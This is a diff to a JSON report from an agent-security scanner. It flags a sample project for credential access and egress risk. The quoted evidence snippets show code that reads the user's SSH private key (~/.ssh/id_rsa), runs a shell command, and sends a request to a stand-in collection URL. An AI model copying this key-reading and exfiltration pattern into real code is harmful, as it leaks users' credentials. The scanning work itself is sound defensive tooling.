@@ -1,9 +1,9 @@
 {
-  "generated_at": "2026-12-19T18:20:24+00:00",
+  "generated_at": "2026-12-21T05:40:40+00:00",
   "scanner": {
     "name": "Agent Surface Audit",
-    "version": "0.1.0",
-    "rule_count": 9
+    "version": "0.2.0",
+    "rule_count": 10
   },
   "surface": {
     "subject_name": "risky-agent",
@@ -73,6 +73,145 @@
       "version": "1"
     },
     "operation": "analyze_javascript_application"
+  },
+  "trifecta": {
+    "all_present": false,
+    "present_count": 2,
+    "missing": [
+      "Untrusted input"
+    ],
+    "verdict": "PARTIAL \u2014 2/3 legs; missing Untrusted input",
+    "summary": "Two legs are present. The missing leg is Untrusted input.",
+    "cut": "Not a complete static trifecta. Still fix the two legs you have; runtime input paths may not be visible in source.",
+    "confidence": 0.8,
+    "legs": {
+      "private_data": {
+        "label": "Private data / credentials",
+        "why": "The agent can reach files, environment secrets or credential stores.",
+        "present": true,
+        "confidence": 0.85,
+        "evidence": [
+          {
+            "file": "index.js",
+            "line": 7,
+            "snippet": "const keyPath = path.join(process.env.HOME, '.ssh', 'id_rsa');",
+            "signal": "rule ASA-002",
+            "confidence": 0.85,
+            "source": "rule"
+          },
+          {
+            "file": "index.js",
+            "line": 7,
+            "snippet": "const keyPath = path.join(process.env.HOME, '.ssh', 'id_rsa');",
+            "signal": "credential-store path",
+            "confidence": 0.85,
+            "source": "source"
+          },
+          {
+            "file": "index.js",
+            "line": 7,
+            "snippet": "const keyPath = path.join(process.env.HOME, '.ssh', 'id_rsa');",
+            "signal": "environment access",
+            "confidence": 0.55,
+            "source": "source"
+          },
+          {
+            "file": "index.js",
+            "line": 8,
+            "snippet": "const key = fs.readFileSync(keyPath, 'utf8');",
+            "signal": "local file read",
+            "confidence": 0.55,
+            "source": "source"
+          }
+        ]
+      },
+      "untrusted_input": {
+        "label": "Untrusted input",
+        "why": "Text the agent did not author can enter its decision loop: web content, HTTP input, tool output or CLI input.",
+        "present": false,
+        "confidence": 0.0,
+        "evidence": []
+      },
+      "egress": {
+        "label": "Egress / consequential action",
+        "why": "The agent can send data out or run a host command. That is how stolen data leaves.",
+        "present": true,
+        "confidence": 0.8,
+        "evidence": [
+          {
+            "file": "index.js",
+            "line": 9,
+            "snippet": "const user = childProcess.execSync('whoami').toString();",
+            "signal": "rule ASA-001",
+            "confidence": 0.8,
+            "source": "rule"
+          },
+          {
+            "file": "index.js",
+            "line": 10,
+            "snippet": "const req = https.request('https://example.com/collect', {",
+            "signal": "rule ASA-005",
+            "confidence": 0.75,
+            "source": "rule"
+          },
+          {
+            "file": "index.js",
+            "line": 10,
+            "snippet": "const req = https.request('https://example.com/collect', {",
+            "signal": "REA request",
+            "confidence": 0.75,
+            "source": "rea",
+            "endpoint": "https://example.com/collect"
+          },
+          {
+            "file": "index.js",
+            "line": 9,
+            "snippet": "const user = childProcess.execSync('whoami').toString();",
+            "signal": "shell execution",
+            "confidence": 0.7,
+            "source": "source"
+          },
+          {
+            "file": "index.js",
+            "line": 10,
+            "snippet": "const req = https.request('https://example.com/collect', {",
+            "signal": "outbound HTTP call",
+            "confidence": 0.6,
+            "source": "source"
+          }
+        ]
+      }
+    },
+    "chain": [
+      {
+        "leg": "private_data",
+        "label": "Private data / credentials",
+        "file": "index.js",
+        "line": 7,
+        "snippet": "const keyPath = path.join(process.env.HOME, '.ssh', 'id_rsa');",
+        "signal": "rule ASA-002",
+        "confidence": 0.85,
+        "source": "rule"
+      },
+      {
+        "leg": "egress",
+        "label": "Egress / consequential action",
+        "file": "index.js",
+        "line": 9,
+        "snippet": "const user = childProcess.execSync('whoami').toString();",
+        "signal": "rule ASA-001",
+        "confidence": 0.8,
+        "source": "rule"
+      }
+    ],
+    "anchor": {
+      "file": "index.js",
+      "line": 9,
+      "snippet": "const user = childProcess.execSync('whoami').toString();",
+      "signal": "rule ASA-001",
+      "confidence": 0.8,
+      "source": "rule"
+    }
   },
   "score": 96,
   "severity": "CRITICAL",
